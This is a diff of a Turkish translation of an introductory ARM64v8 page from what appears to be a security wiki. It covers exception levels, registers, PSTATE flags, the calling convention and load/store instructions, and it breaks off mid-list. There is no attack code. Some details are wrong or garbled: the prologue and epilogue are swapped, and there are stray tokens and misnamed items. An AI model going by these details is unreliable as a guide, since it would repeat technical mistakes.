@@ -1,338 +1,344 @@
-# ARM64v8'e Giriş
+# <span class="translation-source-anchor" id="introduction-to-arm64v8"></span>ARM64v8'e Giriş
 
 {{#include ../../../banners/hacktricks-training.md}}
 
 
-## **Exception Levels - EL (ARM64v8)**
+## <span class="translation-source-anchor" id="exception-levels---el-arm64v8"></span>**İstisna Seviyeleri - EL (ARM64v8)**
 
-ARMv8 mimarisinde Exception Levels (EL'ler) olarak bilinen yürütme seviyeleri, yürütme ortamının ayrıcalık seviyesini ve yeteneklerini tanımlar. EL0'dan EL3'e kadar değişen dört exception seviyesi vardır ve her biri farklı bir amaca hizmet eder:
+Armv8 mimarisinde İstisna Seviyeleri (EL'ler), ayrıcalık düzeyini ve yürütme ortamını tanımlar. Mimari, EL0'dan EL3'e kadar dört seviye tanımlar; ancak belirli bir sistemin, genel bir örnekte açıklanan biçimde her seviyeyi kullanması gerekmez. <sup>[[5]](#references)</sup>
 
 1. **EL0 - Kullanıcı Modu**:
-- En düşük ayrıcalıklı seviyedir ve normal uygulama kodunu yürütmek için kullanılır.
-- EL0'da çalışan uygulamalar birbirlerinden ve sistem yazılımından izole edilir; bu da güvenliği ve kararlılığı artırır.
-2. **EL1 - İşletim Sistemi Kernel Modu**:
-- İşletim sistemi kernel'lerinin çoğu bu seviyede çalışır.
-- EL1, EL0'dan daha fazla ayrıcalığa sahiptir ve sistem kaynaklarına erişebilir; ancak sistem bütünlüğünü korumak için bazı kısıtlamalar vardır. EL0'dan EL1'e `SVC` instruction ile geçilir.
-3. **EL2 - Hypervisor Modu**:
-- Bu seviye virtualization için kullanılır. EL2'de çalışan bir hypervisor, aynı fiziksel donanım üzerinde çalışan birden fazla işletim sistemini (her biri kendi EL1 seviyesinde) yönetebilir.
-- EL2, virtualized ortamların izolasyonu ve kontrolü için özellikler sağlar.
-- Bu nedenle Parallels gibi virtual machine uygulamaları, kernel extension'larına ihtiyaç duymadan EL2 ile etkileşim kurmak ve virtual machine'ler çalıştırmak için `hypervisor.framework` kullanabilir.
-- EL1'den EL2'ye geçmek için `HVC` instruction kullanılır.
-4. **EL3 - Secure Monitor Modu**:
-- En ayrıcalıklı seviyedir ve genellikle secure boot ve trusted execution environment'lar için kullanılır.
-- EL3, secure ve non-secure durumlar arasındaki erişimleri yönetebilir ve kontrol edebilir (secure boot, trusted OS vb.).
-- macOS'ta KPP (Kernel Patch Protection) için kullanılıyordu, ancak artık kullanılmıyor.
-- EL3 artık Apple tarafından kullanılmıyor.
-- EL3'e geçiş genellikle `SMC` (Secure Monitor Call) instruction kullanılarak yapılır.
+   - Bu, en düşük ayrıcalık seviyesidir ve normal uygulama kodunu çalıştırmak için kullanılır.
+   - EL0'da çalışan uygulamalar birbirlerinden ve sistem yazılımlarından yalıtılır; bu da güvenliği ve kararlılığı artırır.
+2. **EL1 - İşletim Sistemi Çekirdeği Modu**:
+   - Çoğu işletim sistemi çekirdeği bu seviyede çalışır.
+   - EL1, EL0'dan daha fazla ayrıcalığa sahiptir ve sistem kaynaklarına erişebilir; ancak sistem bütünlüğünü korumak için bazı kısıtlamalara tabidir. EL0'dan EL1'e SVC komutuyla geçilir.
+3. **EL2 - Hipervizör Modu**:
+   - Bu seviye sanallaştırma için kullanılır. EL2'de çalışan bir hipervizör, aynı fiziksel donanım üzerinde çalışan birden çok işletim sistemini (her biri kendi EL1 seviyesinde) yönetebilir.
+   - EL2, sanallaştırılmış ortamların yalıtımı ve denetimi için özellikler sunar.
+   - Böylece Parallels gibi sanal makine uygulamaları, çekirdek uzantılarına ihtiyaç duymadan EL2 ile etkileşime geçmek ve sanal makineleri çalıştırmak için `hypervisor.framework`'ü kullanabilir.
+   - EL1'den EL2'ye geçmek için `HVC` komutu kullanılır.
+4. **EL3 - Güvenli İzleyici Modu**:
+   - Bu, en yüksek ayrıcalık seviyesidir ve genellikle güvenli önyükleme ile güvenilir yürütme ortamları için kullanılır.
+   - EL3, güvenli ve güvenli olmayan durumlar arasındaki erişimleri yönetip denetleyebilir (örneğin güvenli önyükleme, güvenilir işletim sistemi vb.).
+   - Bu arayüz uygulanmışsa yazılım, `SMC` (Güvenli İzleyici Çağrısı) komutuyla güvenli izleyiciye geçiş ister.
+   - Eski Apple güvenlik materyallerinde, **Çekirdek Yaması Koruması (KPP)** genellikle ayrıcalıklı izleyici düzeyindeki yaptırımlarla birlikte ele alınırdı. Bu, geçmişi anlamak açısından yararlıdır; ancak Apple'ın artık EL3 kullanmadığı ya da her Apple platformunda KPP'nin EL3'te uygulandığı yönündeki kesin iddialar, farklı nesiller için geçerli değildir. Apple'ın güncel belgeleri bunun yerine Çekirdek Bütünlüğü Koruması, Sistem Yardımcı İşlemci Bütünlüğü Koruması, SPTM ve TXM gibi korumalardan söz eder; analiz edilen SoC'yi ve işletim sistemi sürümünü doğrulayın. <sup>[[6]](#references)</sup>
 
-Bu seviyelerin kullanılması, kullanıcı uygulamalarından en ayrıcalıklı sistem yazılımına kadar sistemin farklı yönlerini yönetmek için yapılandırılmış ve güvenli bir yöntem sağlar. ARMv8'in ayrıcalık seviyelerine yaklaşımı, farklı sistem bileşenlerini etkili şekilde izole ederek sistemin güvenliğini ve dayanıklılığını artırır.
+Bu seviyelerin kullanılması, kullanıcı uygulamalarından en ayrıcalıklı sistem yazılımlarına kadar sistemin farklı bileşenlerini yönetmek için yapılandırılmış ve güvenli bir yol sağlar. ARMv8'in ayrıcalık seviyelerine yaklaşımı, farklı sistem bileşenlerinin etkili biçimde yalıtılmasına yardımcı olarak sistemin güvenliğini ve sağlamlığını artırır.
 
-## **Registers (ARM64v8)**
+## <span class="translation-source-anchor" id="registers-arm64v8"></span>**Yazmaçlar (ARM64v8)**
 
-ARM64'te `x0` ile `x30` arasında etiketlenmiş **31 genel amaçlı register** bulunur. Her biri **64-bit** (8-byte) değer saklayabilir. Yalnızca 32-bit değer gerektiren işlemler için aynı register'lara `w0` ile `w30` adları kullanılarak 32-bit modda erişilebilir.
+ARM64'te **31 genel amaçlı yazmaç** bulunur; bunlar `x0` ile `x30` arasında etiketlenmiştir. Her biri **64 bitlik** (8 bayt) bir değer saklayabilir. 32 bitlik işlemlerde aynı yazmaçlara `w0` ile `w30` olarak erişilir. <sup>[[5]](#references)</sup>
 
-1. **`x0`** ile **`x7`** - Bunlar genellikle scratch register olarak ve subroutine'lere parametre geçirmek için kullanılır.
-- **`x0`** ayrıca bir function'ın return data'sını taşır
-2. **`x8`** - Linux kernel'de `x8`, `svc` instruction için system call number olarak kullanılır. **macOS'ta kullanılan register x16'dır!**
-3. **`x9`** ile **`x15`** - Genellikle local variable'lar için kullanılan diğer temporary register'lardır.
-4. **`x16`** ve **`x17`** - **Intra-procedural Call Register'lar**. Immediate value'lar için temporary register'lardır. Ayrıca indirect function call'lar ve PLT (Procedure Linkage Table) stub'ları için kullanılırlar.
-- **`x16`**, macOS'ta **`svc`** instruction için **system call number** olarak kullanılır.
-5. **`x18`** - **Platform register**. Genel amaçlı register olarak kullanılabilir; ancak bazı platformlarda platforma özel kullanımlar için ayrılmıştır: Windows'ta mevcut thread environment block'a pointer veya **Linux kernel'de o anda yürütülen task structure'ını** göstermek için kullanılır.
-6. **`x19`** ile **`x28`** - Bunlar callee-saved register'lardır. Bir function, caller'ı için bu register'ların değerlerini korumalıdır; bu nedenle stack'te saklanır ve caller'a dönmeden önce geri yüklenir.
-7. **`x29`** - Stack frame'i takip etmek için kullanılan **frame pointer**. Bir function çağrıldığı için yeni bir stack frame oluşturulduğunda **`x29`** register'ı **stack'te saklanır** ve **yeni** frame pointer adresi (**`sp`** adresi) bu register'a **saklanır**.
-- Bu register **genel amaçlı register** olarak da kullanılabilir; ancak genellikle **local variable**'lara referans olarak kullanılır.
-8. **`x30`** veya **`lr`** - **Link register**. Bir `BL` (Branch with Link) veya `BLR` (Branch with Link to Register) instruction'ı çalıştırıldığında **`pc`** değerini bu register'a kaydederek **return address**'i tutar.
-- Diğer herhangi bir register gibi kullanılabilir.
-- Mevcut function yeni bir function çağıracaksa ve bu nedenle `lr`'yi overwrite edecekse, başlangıçta onu stack'te saklar; bu epilogue'dur (`stp x29, x30 , [sp, #-48]; mov x29, sp` -> `fp` ve `lr`'yi sakla, alan oluştur ve yeni `fp`'yi al) ve sonunda geri yükler; bu da prologue'dur (`ldp x29, x30, [sp], #48; ret` -> `fp` ve `lr`'yi geri yükle ve return et).
-9. **`sp`** - Stack'in tepesini takip etmek için kullanılan **stack pointer**.
-- **`sp`** değeri her zaman en az bir **quadword** **alignment**'ında tutulmalıdır; aksi hâlde bir alignment exception oluşabilir.
-10. **`pc`** - Bir sonraki instruction'ı gösteren **program counter**. Bu register yalnızca exception oluşturma, exception return ve branch işlemleri aracılığıyla güncellenebilir. Bu register'ı okuyabilen tek normal instruction'lar, **`pc`** adresini **`lr`**'ye (Link Register) kaydetmek için kullanılan branch with link instruction'larıdır (BL, BLR).
-11. **`xzr`** - **Zero register**. 32-bit register biçiminde **`wzr`** olarak da adlandırılır. Sıfır değerini kolayca elde etmek (yaygın bir işlem) veya **`subs`** kullanarak karşılaştırma yapmak için kullanılabilir; örneğin **`subs XZR, Xn, #10`**, resulting data'yı hiçbir yerde saklamaz (**`xzr`** içine).
+1. **`x0`** ile **`x7`** arası — Bunlar genellikle geçici yazmaçlar olarak ve alt yordamlarına parametre aktarmak için kullanılır.
+   - **`x0`** ayrıca bir fonksiyonun dönüş verisini taşır.
+2. **`x8`** — Linux çekirdeğinde `x8`, `svc` komutunun sistem çağrısı numarası olarak kullanılır. **macOS'ta kullanılan yazmaç x16'dır!**
+3. **`x9`** ile **`x15`** arası — Genellikle yerel değişkenler için kullanılan diğer geçici yazmaçlar.
+4. **`x16`** ve **`x17`** — **Yordam içi çağrı yazmaçları**. Anlık değerler için kullanılan geçici yazmaçlardır. Dolaylı fonksiyon çağrılarında ve PLT (Yordam Bağlantı Tablosu) saplamalarında da kullanılırlar.
+   - **macOS**'ta **`x16`** , **`svc`** talimatı için **sistem çağrısı numarası** olarak kullanılır.
+5. **`x18`** — **Platform yazmacı**. Genel amaçlı yazmaç olarak kullanılabilir, ancak bazı platformlarda platforma özgü kullanımlar için ayrılmıştır: Windows'ta mevcut iş parçacığının ortam bloğuna işaret eder; Linux çekirdeğinde ise o anda **yürütülmekte olan görev yapısına** işaret eder.
+6. **`x19`** ile **`x28`** arası — Bunlar çağrılan tarafından korunması gereken yazmaçlardır. Bir fonksiyon, çağıran için bu yazmaçların değerlerini korumalıdır; bu nedenle değerler yığına kaydedilir ve çağırana dönmeden önce geri yüklenir.
+7. **`x29`** — Yığın çerçevesini izlemek için kullanılan **çerçeve işaretçisi** . Bir fonksiyon çağrısı nedeniyle yeni bir yığın çerçevesi oluşturulduğunda, **`x29`** yazmacı **yığına kaydedilir** ve **yeni** çerçeve işaretçisi adresi (**`sp`** adresi) **bu yazmaca kaydedilir**.
+   - Bu yazmaç genel amaçlı bir **yazmaç** olarak da kullanılabilir; ancak genellikle **yerel değişkenlere** başvurmak için kullanılır.
+8. **`x30`** veya **`lr`** — **Bağlantı yazmacı** . Bir `BL` (Bağlantılı Dallanma) ya da `BLR` (Yazmaca Bağlantılı Dallanma) komutu yürütüldüğünde **dönüş adresini** tutar; bu sırada **`pc`** değeri bu yazmaca kaydedilir.
+   - Diğer yazmaçlar gibi de kullanılabilir.
+   - Geçerli fonksiyon yeni bir fonksiyon çağıracak ve dolayısıyla `lr`'nin üzerine yazacaksa, başlangıçta onu yığına kaydeder; bu, sonlandırma kodudur (`stp x29, x30 , [sp, #-48]; mov x29, sp` -> `fp` ve `lr`'yi kaydet, yer aç ve yeni `fp`'yi al) ve sonunda geri yükler; bu da başlangıç kodudur (`ldp x29, x30, [sp], #48; ret` -> `fp` ve `lr`'yi geri yükle ve dön).
+9. **`sp`** — Yığının üstünü izlemek için kullanılan **yığın işaretçisi**.
+   - **`sp`** değeri her zaman en az **quadword** **hizalamasında** tutulmalıdır; aksi takdirde hizalama hatası oluşabilir.
+10. **`pc`** — Sonraki komutu gösteren **program sayacı**. Bu yazmaç yalnızca istisna oluşturma, istisnadan dönüş ve dallanma işlemleriyle güncellenebilir. Bu yazmacı okuyabilen tek olağan komutlar, **`pc`** adresini **`lr`** 'ye (Bağlantı Yazmacı) kaydetmek için kullanılan bağlantılı dallanma komutlarıdır (BL, BLR).
+11. **`xzr`** - **Sıfır yazmacı**. 32 bitlik yazmaç biçiminde **`wzr`** olarak da adlandırılır: **32** Sıfır değerini kolayca elde etmek (yaygın bir işlem) veya **`subs`** kullanarak karşılaştırma yapmak için kullanılabilir; örneğin **`subs XZR, Xn, #10`** komutu, elde edilen veriyi hiçbir yere kaydetmez (**`xzr`** içine).
 
-**`Wn`** register'ları, **`Xn`** register'larının **32-bit** sürümüdür.
+**`Wn`** yazmaçları, **`Xn`** yazmacının **32 bitlik** sürümüdür.
 
 > [!TIP]
-> X0 - X18 arasındaki register'lar volatile'dır; bu, function call'lar ve interrupt'lar tarafından değerlerinin değiştirilebileceği anlamına gelir. Ancak X19 - X28 arasındaki register'lar non-volatile'dır; yani değerleri function call'lar arasında korunmalıdır ("callee saved").
+> X0 - X18 arasındaki yazmaçlar geçicidir; yani işlev çağrıları ve kesmeler değerlerini değiştirebilir. Buna karşılık X19 - X28 arasındaki yazmaçlar geçici değildir; yani işlev çağrıları boyunca değerleri korunmalıdır ("çağrılan tarafından saklanan").
 
-### SIMD ve Floating-Point Register'ları
+### <span class="translation-source-anchor" id="simd-and-floating-point-registers"></span>SIMD ve kayan noktalı sayı yazmaçları
 
-Ayrıca optimized single instruction multiple data (SIMD) işlemlerinde ve floating-point arithmetic gerçekleştirmek için kullanılabilen **128-bit uzunluğunda 32 register** daha vardır. Bunlara Vn register'ları denir; ancak **64**-bit, **32**-bit, **16**-bit ve **8**-bit olarak da çalışabilirler ve bu durumda **`Qn`**, **`Dn`**, **`Sn`**, **`Hn`** ve **`Bn`** olarak adlandırılırlar.
+Ayrıca, optimize edilmiş tek komutlu çoklu veri (SIMD) işlemlerinde ve kayan nokta aritmetiği yapmak için kullanılabilen **128 bit uzunluğunda 32 yazmaç** daha vardır. Bunlara Vn yazmaçları denir; ancak **64**-bit, **32**-bit, **16** bit ve **8** bit olarak da çalışabilirler; bu durumda sırasıyla **`Qn`**, **`Dn`**, **`Sn`**, **`Hn`** ve **`Bn`** olarak adlandırılırlar.
 
-### System Register'lar
+### <span class="translation-source-anchor" id="system-registers"></span>Sistem yazmaçları
 
-**Processor davranışını** **izlemek** ve **kontrol etmek** için kullanılan, special-purpose register'lar (SPR'ler) olarak da adlandırılan **yüzlerce system register** vardır.\
-Bunlar yalnızca özel instruction'lar olan **`mrs`** ve **`msr`** kullanılarak okunabilir veya ayarlanabilir.
+**Özel amaçlı yazmaçlar (SPR) olarak da adlandırılan yüzlerce sistem yazmacı**, **işlemcilerin** davranışını **izlemek** ve **denetlemek** için kullanılır.\
+Bunlar yalnızca **`mrs`** ve **`msr`** özel komutları kullanılarak okunabilir veya ayarlanabilir.
 
-**`TPIDR_EL0`** ve **`TPIDDR_EL0`** special register'larına reverse engineering sırasında sıkça rastlanır. `EL0` suffix'i, register'a erişilebilecek **minimum exception** seviyesini belirtir (bu durumda EL0, normal programların çalıştığı normal exception (privilege) seviyesidir).\
-Bunlar genellikle **thread-local storage** memory region'ının **base address**'ini saklamak için kullanılır. Genellikle ilki EL0'da çalışan programlar tarafından okunabilir ve yazılabilir; ikincisi ise EL0'dan okunabilir ve EL1'den (kernel gibi) yazılabilir.
+**`TPIDR_EL0`** ve **`TPIDDR_EL0`** özel yazmaçlarına tersine mühendislik sırasında sıkça rastlanır. `EL0` son eki, yazmaca erişilebilen **en düşük istisna düzeyini** belirtir (bu örnekte EL0, normal programların çalıştığı olağan istisna (ayrıcalık) düzeyidir).\
+Bunlar genellikle bellek bölgesindeki **iş parçacığına özgü depolamanın temel adresini** saklamak için kullanılır. Genellikle ilk yazmaç, EL0'da çalışan programlar tarafından okunup yazılabilir; ancak ikincisi EL0'dan okunabilir ve EL1'den (çekirdek gibi) yazılabilir.
 
 - `mrs x0, TPIDR_EL0 ; Read TPIDR_EL0 into x0`
 - `msr TPIDR_EL0, X0 ; Write x0 into TPIDR_EL0`
 
 ### **PSTATE**
 
-**PSTATE**, çeşitli process bileşenlerini işletim sistemi tarafından görülebilen **`SPSR_ELx`** special register'ında serialize edilmiş şekilde içerir; burada X, tetiklenen exception'ın **permission** **level**'ıdır (bu, exception sona erdiğinde process state'in geri yüklenmesini sağlar).\
-Erişilebilen field'lar şunlardır:
+**PSTATE** , işlemci durum alanlarını içerir. Bir istisna oluştuğunda, ilgili durum **`SPSR_ELx`** içine kaydedilir; burada `x`, istisnayı işleyen istisna düzeyini belirtir. Böylece dönüş sırasında durum geri yüklenebilir.\
+Erişilebilen alanlar şunlardır:
 
 <figure><img src="../../../images/image (1196).png" alt=""><figcaption></figcaption></figure>
 
-- **`N`**, **`Z`**, **`C`** ve **`V`** condition flag'leri:
-- **`N`**, işlemin negatif bir sonuç ürettiği anlamına gelir
-- **`Z`**, işlemin sıfır ürettiği anlamına gelir
-- **`C`**, işlemin carry oluşturduğu anlamına gelir
-- **`V`**, işlemin signed overflow ürettiği anlamına gelir:
-- İki pozitif sayının toplamı negatif bir sonuç üretir.
-- İki negatif sayının toplamı pozitif bir sonuç üretir.
-- Subtraction işleminde, büyük bir negatif sayı daha küçük bir pozitif sayıdan (veya tersi) çıkarıldığında ve sonuç verilen bit size aralığında temsil edilemediğinde.
-- Processor işlemin signed veya unsigned olduğunu doğrudan bilemez; bu nedenle işlemlerde C ve V'yi kontrol eder ve signed veya unsigned olması durumunda carry oluşup oluşmadığını belirtir.
+- **`N`**, **`Z`**, **`C`** ve **`V`** koşul bayrakları:
+  - **`N`** , işlemin negatif bir sonuç verdiğini belirtir.
+  - **`Z`** , işlemin sıfır sonucunu verdiğini belirtir.
+  - **`C`** , işlemde elde oluştuğunu belirtir.
+  - **`V`** , işlemin işaretli taşma oluşturduğunu belirtir:
+    - İki pozitif sayının toplamı negatif bir sonuç verir.
+    - İki negatif sayının toplamı pozitif bir sonuç verir.
+    - Çıkarma işleminde, büyük bir negatif sayı daha küçük bir pozitif sayıdan (veya tam tersi) çıkarıldığında ve sonuç verilen bit genişliğinin aralığında temsil edilemediğinde.
+    - İşlemcinin işlemin işaretli olup olmadığını bilmediği açıktır; bu nedenle işlemler sırasında C ve V bayraklarını kontrol eder ve işaretli ya da işaretsiz olmasına bağlı olarak elde oluşup oluşmadığını belirtir.
 
 > [!WARNING]
-> Tüm instruction'lar bu flag'leri güncellemez. **`CMP`** veya **`TST`** gibi bazıları günceller; **`ADDS`** gibi s suffix'ine sahip diğer instruction'lar da bunu yapar.
+> Tüm yönergeler bu bayrakları güncellemez. **`CMP`** veya **`TST`** gibi bazıları günceller, s son eki olan **`ADDS`** gibi diğerleri de günceller.
 
-- Mevcut **register width (`nRW`) flag'i**: Flag 0 değerini taşıyorsa program devam ettirildiğinde AArch64 execution state'te çalışır.
-- Mevcut **Exception Level** (**`EL`**): EL0'da çalışan normal bir program 0 değerine sahip olur
-- **Single stepping** flag'i (**`SS`**): Debugger'lar tarafından, bir exception aracılığıyla **`SPSR_ELx`** içindeki SS flag'i 1'e ayarlanarak single step yapmak için kullanılır. Program bir step çalıştırır ve single step exception oluşturur.
-- **Illegal exception** state flag'i (**`IL`**): Privileged software geçersiz bir exception level transferi gerçekleştirdiğinde bunu işaretlemek için kullanılır; bu flag 1'e ayarlanır ve processor illegal state exception tetikler.
-- **`DAIF`** flag'leri: Bu flag'ler privileged bir programın belirli external exception'ları seçerek mask'lemesini sağlar.
-- **`A`** değeri 1 ise **asynchronous abort**'lar tetiklenir. **`I`**, external hardware **Interrupt Requests**'lere (IRQ'lar) yanıt verilip verilmeyeceğini yapılandırır; F ise **Fast Interrupt Requests** (FIR'lar) ile ilgilidir.
-- **Stack pointer select** flag'leri (**`SPS`**): EL1 ve üzeri seviyelerde çalışan privileged programlar, kendi stack pointer register'larını ve user-model olanı (örneğin `SP_EL1` ile `EL0` arasında) kullanmak arasında geçiş yapabilir. Bu geçiş **`SPSel`** special register'ına yazılarak gerçekleştirilir. Bu işlem EL0'dan yapılamaz.
+- Geçerli **kayıt genişliği (`nRW`) bayrağı**: Bayrak 0 değerini taşıyorsa program, devam ettirildiğinde AArch64 yürütme durumunda çalışır.
+- Geçerli **İstisna Düzeyi** (**`EL`**): EL0'da çalışan sıradan bir programın değeri 0 olur.
+- **Tek adım** bayrağı (**`SS`**): Hata ayıklayıcılar tarafından tek adımlı yürütme için kullanılır; bir istisna aracılığıyla **`SPSR_ELx`** içindeki SS bayrağı 1 olarak ayarlanır. Program bir adım çalışır ve tek adım istisnası oluşturur.
+- **Geçersiz istisna** durumu bayrağı (**`IL`**): Ayrıcalıklı yazılım geçersiz bir istisna düzeyi aktarımı gerçekleştirdiğinde bunu işaretlemek için kullanılır. Bu bayrak 1'e ayarlanır ve işlemci geçersiz durum istisnası tetikler.
+- **`DAIF`** bayrakları: Bu bayraklar, ayrıcalıklı bir programın belirli harici istisnaları seçerek maskelemesine olanak tanır.
+  - **`A`** değeri 1 ise **asenkron abortlar** tetiklenir. **`I`** , harici donanım **Kesme İsteklerine** (IRQ'lar) yanıt verilmesini yapılandırır; F ise **Hızlı Kesme İstekleriyle** (FIR'lar) ilgilidir.
+- **Yığın işaretçisi seçimi** bayrağı (**`SPS`**): EL1 ve üzerinde çalışan ayrıcalıklı programlar, kendi yığın işaretçisi kayıtlarını kullanmak ile kullanıcı modeli yığın işaretçisini kullanmak arasında geçiş yapabilir (ör. `SP_EL1` ile `EL0` arasında). Bu geçiş, **`SPSel`** özel yazmacına yazılarak gerçekleştirilir. Bu işlem EL0'dan yapılamaz.
 
-## **Calling Convention (ARM64v8)**
+## <span class="translation-source-anchor" id="calling-convention-arm64v8"></span>**Çağrı Kuralı (ARM64v8)**
 
-ARM64 calling convention, bir function'ın **ilk sekiz parametresinin** **`x0`** ile **`x7`** arasındaki register'larda geçirilmesini belirtir. **Ek** parametreler **stack** üzerinde geçirilir. **Return** değeri **`x0`** register'ında, **128 bit uzunluğundaysa** ayrıca **`x1`** register'ında geçirilir. **`x19`** ile **`x30`** arasındaki register'lar ve **`sp`** register'ı function call'lar boyunca **korunmalıdır**.
+ARM64 çağrı kuralına göre bir işlevin **ilk sekiz parametresi** **`x0` ile `x7`** arasındaki yazmaçlarda iletilir. **Ek** parametreler **yığında** iletilir. **Dönüş** değeri **`x0`** yazmacında, **128 bit uzunluğundaysa** ayrıca **`x1`** yazmacında iletilir. **`x19`** ile **`x30`** arasındaki yazmaçlar ve **`sp`** yazmacı, işlev çağrıları boyunca **korunmalıdır** .
 
-Assembly'de bir function okurken **function prologue** ve **epilogue**'unu arayın. **Prologue** genellikle **frame pointer'ı (`x29`) kaydetmeyi**, **yeni bir frame pointer ayarlamayı** ve **stack alanı ayırmayı** içerir. **Epilogue** genellikle kaydedilen frame pointer'ı geri yüklemeyi ve function'dan **return** etmeyi içerir.
+Bir işlevi assembly dilinde okurken **işlev önsözüne ve sonsözüne** dikkat edin. **Önsöz** genellikle **çerçeve işaretçisinin (`x29`) kaydedilmesini**, yeni bir **çerçeve işaretçisi** **ayarlamayı** ve yığın alanı **ayırmayı**. **Sonsöz** genellikle **kaydedilmiş çerçeve işaretçisinin geri yüklenmesini** ve işlevden **dönülmesini** içerir.
 
-### Swift'te Calling Convention
+### <span class="translation-source-anchor" id="calling-convention-in-swift"></span>Swift'te Çağrı Kuralı
 
-Swift'in kendi **calling convention**'ı vardır ve [**https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#arm64**](https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#arm64) adresinde bulunabilir.
+Swift'in **çağrı kuralı** vardır; bu kural [**https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#arm64**](https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#arm64) adresinde bulunabilir.
 
-## **Common Instructions (ARM64v8)**
+## <span class="translation-source-anchor" id="common-instructions-arm64v8"></span>**Yaygın Yönergeler (ARM64v8)**
 
-ARM64 instruction'ları genellikle **`opcode dst, src1, src2`** formatına sahiptir; burada **`opcode`**, gerçekleştirilecek işlemdir (`add`, `sub`, `mov` vb.), **`dst`**, sonucun saklanacağı **destination** register'ıdır ve **`src1`** ile **`src2`**, **source** register'larıdır. Source register'lar yerine immediate value'lar da kullanılabilir.
+ARM64 yönergeleri genellikle **`opcode dst, src1, src2`** **`opcode`** biçimindedir; burada **operation** (işlem), yapılacak işlemdir (`add`, `sub`, `mov` vb.); **`dst`** , sonucun saklanacağı **destination** (hedef) yazmacıdır; **`src1`** ve **`src2`** ise **source** (kaynak) yazmaçlarıdır. Kaynak yazmaçların yerine anlık değerler de kullanılabilir.
 
-- **`mov`**: Bir **register**'daki değeri başka bir **register**'a **taşır**.
-- Example: `mov x0, x1` — Bu, `x1`'deki değeri `x0`'a taşır.
-- **`ldr`**: Bir değeri **memory**'den **register**'a **yükler**.
-- Example: `ldr x0, [x1]` — `x1` tarafından gösterilen memory location'daki değeri `x0`'a yükler.
-- **Offset mode**: Origin pointer'ı etkileyen bir offset şu şekilde belirtilir:
-- `ldr x2, [x1, #8]`, bu işlem x1 + 8 değerini x2'ye yükler
-- `ldr x2, [x0, x1, lsl #2]`, bu işlem x0 array'inden, x1 (index) \* 4 konumundaki bir object'i x2'ye yükler
-- **Pre-indexed mode**: Hesaplamaları origin'e uygular, sonucu alır ve yeni origin'i origin'e kaydeder.
-- `ldr x2, [x1, #8]!`, bu işlem `x1 + 8` değerini `x2`'ye yükler ve `x1`'e `x1 + 8` sonucunu kaydeder
-- `str lr, [sp, #-4]!`, link register'ı sp'de saklar ve sp register'ını günceller
-- **Post-index mode**: Önceki moda benzer; ancak memory address'e erişilir, ardından offset hesaplanır ve kaydedilir.
-- `ldr x0, [x1], #8`, `x1`'i `x0`'a yükler ve x1'i `x1 + 8` ile günceller
-- **PC-relative addressing**: Bu durumda yüklenecek address, PC register'ına göre hesaplanır
-- `ldr x1, =_start`, `_start` symbol'ünün başladığı address'i mevcut PC'ye göre x1'e yükler.
-- **`str`**: Bir **register**'daki değeri **memory**'ye **sakar**.
-- Example: `str x0, [x1]` — `x0`'daki değeri `x1` tarafından gösterilen memory location'a saklar.
-- **`ldp`**: **Load Pair of Registers**. Bu instruction, **ardışık memory** location'larından **iki register** yükler. Memory address genellikle başka bir register'daki değere offset eklenerek oluşturulur.
-- Example: `ldp x0, x1, [x2]` — `x0` ve `x1`'i sırasıyla `x2` ve `x2 + 8` memory location'larından yükler.
-- **`stp`**: **Store Pair of Registers**. Bu instruction, **ardışık memory** location'larına **iki register** saklar. Memory address genellikle başka bir register'daki değere offset eklenerek oluşturulur.
-- Example: `stp x0, x1, [sp]` — `x0` ve `x1`'i sırasıyla `sp` ve `sp + 8` memory location'larına saklar.
-- `stp x0, x1, [sp, #16]!` — `x0` ve `x1`'i sırasıyla `sp+16` ve `sp + 24` memory location'larına saklar ve `sp`'yi `sp+16` ile günceller.
-- **`add`**: İki register'ın değerlerini **toplar** ve sonucu bir register'a saklar.
-- Syntax: add(s) Xn1, Xn2, Xn3 | #imm, \[shift #N | RRX]
-- Xn1 -> Destination
-- Xn2 -> Operand 1
-- Xn3 | #imm -> Operand 2 (register veya immediate)
-- \[shift #N | RRX] -> Bir shift gerçekleştirir veya RRX çağırır
-- Example: `add x0, x1, x2` — `x1` ve `x2` değerlerini toplar ve sonucu `x0`'da saklar.
-- `add x5, x5, #1, lsl #12` — Bu, 4096'ya eşittir (1'i 12 kez shifter) -> 1 0000 0000 0000 0000
-- **`adds`** Bir `add` gerçekleştirir ve flag'leri günceller
-- **`sub`**: İki register'ın değerlerini **çıkarır** ve sonucu bir register'a saklar.
-- **`add`** **syntax**'ına bakın.
-- Example: `sub x0, x1, x2` — `x2` değerini `x1`'den çıkarır ve sonucu `x0`'da saklar.
-- **`subs`** `sub` gibidir, ancak flag'i günceller
-- **`mul`**: **İki register** değerini **çarpar** ve sonucu bir register'a saklar.
-- Example: `mul x0, x1, x2` — `x1` ve `x2` değerlerini çarpar ve sonucu `x0`'da saklar.
-- **`div`**: Bir register'ın değerini diğeriyle **böler** ve sonucu bir register'a saklar.
-- Example: `div x0, x1, x2` — `x1` değerini `x2`'ye böler ve sonucu `x0`'da saklar.
+- **`mov`**: Bir değeri bir **yazmaçtan** diğerine **taşır** .
+  - Örnek: `mov x0, x1` — `x1` içindeki değer `x0`'a taşınır.
+- **`ldr`**: **bellekten** bir değeri **yazmaca** **yükler** .
+  - Örnek: `ldr x0, [x1]` — `x1`'in gösterdiği bellek konumundaki değer `x0`'a yüklenir.
+  - **Ofset modu**: Başlangıç işaretçisini etkileyen bir ofset belirtilir; örneğin:
+    - `ldr x2, [x1, #8]`; bu, x1 + 8 konumundaki değeri x2'ye yükler.
+    - `ldr x2, [x0, x1, lsl #2]`; bu, x0 dizisinden x1 konumundaki (indeks) \* 4 nesnesini x2'ye yükler.
+  - **Ön indeksli mod**: Başlangıç değeri üzerinde hesaplama yapılır, sonuç alınır ve yeni başlangıç değeri de başlangıç yazmacına kaydedilir.
+    - `ldr x2, [x1, #8]!`; `x1 + 8` değerini `x2`'ye yükler ve `x1 + 8` sonucunu x1'e kaydeder.
+    - `str lr, [sp, #-4]!`; bağlantı yazmacını sp'ye kaydeder ve sp yazmacını günceller.
+  - **Son indeksli mod**: Önceki gibidir; ancak önce bellek adresine erişilir, sonra ofset hesaplanıp kaydedilir.
+    - `ldr x0, [x1], #8`; `x1`'i `x0`'a yükler ve x1'i `x1 + 8` ile günceller.
